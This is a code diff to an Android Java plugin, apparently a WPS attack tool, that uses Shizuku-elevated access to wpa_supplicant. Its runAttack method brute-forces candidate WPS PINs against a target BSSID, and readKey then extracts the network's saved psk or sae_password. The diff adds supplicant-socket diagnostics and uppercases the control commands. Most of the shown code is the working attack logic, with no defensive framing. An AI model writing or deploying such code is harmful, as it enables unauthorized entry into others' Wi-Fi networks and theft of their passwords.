@@ -123,6 +123,27 @@ public class WpsPlugin extends Plugin {
     return true;
   }
 
+  private void logDiag(){
+    log("--- diagnostico ---");
+    log("grupos: " + ShizukuHelper.exec("id -G", 8000).text());
+    log("proc: " + ShizukuHelper.exec("ps -A | grep -i wpa", 8000).text());
+    log("prop: " + ShizukuHelper.exec("getprop | grep -i supplicant", 8000).text());
+    for (String d : SOCKET_DIRS){
+      ShizukuHelper.R ls = ShizukuHelper.exec("ls -la '" + d + "' 2>&1", 8000);
+      log("== " + d + " code=" + ls.code);
+      log(ls.text());
+      for (String raw : ls.out.split("\n")){
+        String[] parts = raw.trim().split("\\s+");
+        if (parts.length == 0) continue;
+        String name = parts[parts.length - 1];
+        if (!name.matches("^wlan\\d+.*")) continue;
+        ShizukuHelper.R p = ShizukuHelper.exec(WCLI + " '" + d + "/" + name + "' PING", 8000);
+        log("PING " + name + " code=" + p.code + " out=" + p.out.trim() + " err=" + p.err.trim());
+      }
+    }
+    log("--- fim ---");
+  }
+
   // ---------- status ----------
   @PluginMethod
   public void status(PluginCall call){
@@ -207,7 +228,7 @@ public class WpsPlugin extends Plugin {
         if (!name.matches("^wlan\\d+.*")) continue;
         suppDir = d;
         suppIface = name;
-        ShizukuHelper.R pong = cli("ping", 6000);
+        ShizukuHelper.R pong = cli("PING", 6000);
         if (pong.out.contains("PONG")) return true;
         suppDir = null;
         suppIface = null;
@@ -261,11 +282,16 @@ public class WpsPlugin extends Plugin {
   private void runAttack(PluginCall call, String bssid, String ssid){
     cancelled = false;
     if (!ShizukuHelper.granted()){ call.reject("shizuku sem permissao"); return; }
-    if (!bindSupplicant()){ call.reject("nao consegui falar com o supplicant"); return; }
+    if (!bindSupplicant()){
+      log("nao consegui falar com o supplicant");
+      logDiag();
+      call.reject("nao consegui falar com o supplicant");
+      return;
+    }
 
     log("supplicant: " + suppDir + " / " + suppIface);
     log("cli: " + cliPath);
-    cli("wps_cancel", 8000);
+    cli("WPS_CANCEL", 8000);
     sleep(800);
 
     List<String> pins = WpsPin.candidates(bssid, ssid);
@@ -278,14 +304,14 @@ public class WpsPlugin extends Plugin {
 
       String pin = pins.get(i);
       log("[" + (i + 1) + "/" + pins.size() + "] PIN " + pin);
-      ShizukuHelper.R r = cli("wps_pin " + bssid + " " + pin, 12000);
+      ShizukuHelper.R r = cli("WPS_PIN " + bssid + " " + pin, 12000);
       if (!r.out.contains("OK")){ log("  recusado: " + r.text()); continue; }
 
       String state = "timeout";
       for (int t = 0; t < 22; t++){
         sleep(1500);
         if (cancelled) break;
-        String st = cli("status", 6000).out;
+        String st = cli("STATUS", 6000).out;
         if (st.contains("wpa_state=COMPLETED")) { state = "ok"; break; }
         if (st.contains("WPS_FAIL") || st.contains("WPS_TIMEOUT")) { state = "fail"; break; }
       }
@@ -294,7 +320,7 @@ public class WpsPlugin extends Plugin {
         log("  conectado, lendo chave");
         String psk = readKey(bssid);
         if (psk != null){
-          cli("save_config", 8000);
+          cli("SAVE_CONFIG", 8000);
           JSObject res = new JSObject();
           res.put("ssid", ssid);
           res.put("bssid", bssid);
@@ -308,14 +334,14 @@ public class WpsPlugin extends Plugin {
         log("  " + state);
       }
 
-      cli("wps_cancel", 8000);
+      cli("WPS_CANCEL", 8000);
       sleep(1200);
     }
     call.reject("nenhum PIN funcionou");
   }
 
   private String readKey(String bssid){
-    String nets = cli("list_networks", 10000).out;
+    String nets = cli("LIST_NETWORKS", 10000).out;
     String id = null;
     for (String line : nets.split("\n")){
       if (!line.toLowerCase(Locale.US).contains(bssid.toLowerCase(Locale.US))) continue;
@@ -324,12 +350,12 @@ public class WpsPlugin extends Plugin {
     }
     if (id == null) return null;
 
-    cli("enable_network " + id, 8000);
-    cli("select_network " + id, 8000);
+    cli("ENABLE_NETWORK " + id, 8000);
+    cli("SELECT_NETWORK " + id, 8000);
     sleep(2500);
 
     for (String f : new String[]{ "psk", "sae_password" }){
-      String raw = cli("get_network " + id + " " + f, 8000).out;
+      String raw = cli("GET_NETWORK " + id + " " + f, 8000).out;
       int idx = raw.indexOf(f + "=");
       if (idx < 0) continue;
       String v = raw.substring(idx + f.length() + 1).trim().replace("\"", "");
